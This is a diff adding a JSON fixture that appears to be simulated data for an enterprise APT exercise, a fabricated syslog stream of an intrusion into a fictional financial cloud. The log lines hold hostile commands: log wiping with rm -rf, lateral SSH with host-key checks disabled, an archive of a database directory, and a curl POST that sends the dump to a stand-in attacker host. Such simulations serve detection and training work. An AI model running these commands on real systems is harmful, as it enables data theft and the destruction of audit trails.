@@ -1,0 +1,17 @@
+{
+  "campaign_name": "Operation Stark Tower \u2014 Multi-Stage Enterprise APT Simulation",
+  "threat_actor": "APT-STARK-RED",
+  "target_organization": "Stark Industries Financial Cloud",
+  "raw_syslog_stream": [
+    "Dec 06 14:15:01 bastion-prod-01 sshd[18410]: Failed password for invalid user admin from 198.51.100.77 port 49152 ssh2",
+    "Dec 06 14:15:03 bastion-prod-01 sshd[18412]: Failed password for invalid user root from 198.51.100.77 port 49154 ssh2",
+    "Dec 06 14:15:05 bastion-prod-01 sshd[18415]: Failed password for user dev-ops-svc from 198.51.100.77 port 49158 ssh2",
+    "Dec 06 14:15:09 bastion-prod-01 sshd[18420]: Accepted password for dev-ops-svc from 198.51.100.77 port 49160 ssh2",
+    "Dec 06 14:15:22 bastion-prod-01 sudo: dev-ops-svc : TTY=pts/2 ; PWD=/home/dev-ops-svc ; USER=root ; COMMAND=/bin/bash",
+    "Dec 06 14:15:35 bastion-prod-01 auditd[19001]: type=EXECVE msg=audit(1701872135.102:410): rm -rf /var/log/auth.log /var/log/audit/audit.log",
+    "Dec 06 14:15:48 bastion-prod-01 kernel[19044]: ssh -i /root/.ssh/id_rsa root@10.0.4.15 -p 22 -o StrictHostKeyChecking=no",
+    "Dec 06 14:16:02 db-cluster-04 sshd[22104]: Accepted publickey for root from 10.0.0.5 port 51230 ssh2: RSA SHA256:7uK... (psexec/ssh lateral)",
+    "Dec 06 14:16:20 db-cluster-04 kernel[22310]: tar -czvf /tmp/customer_vault_dump.tar.gz /var/lib/postgresql/data/",
+    "Dec 06 14:16:35 db-cluster-04 curl[22350]: curl -X POST -F file=@/tmp/customer_vault_dump.tar.gz https://198.51.100.77:8443/exfil"
+  ]
+}
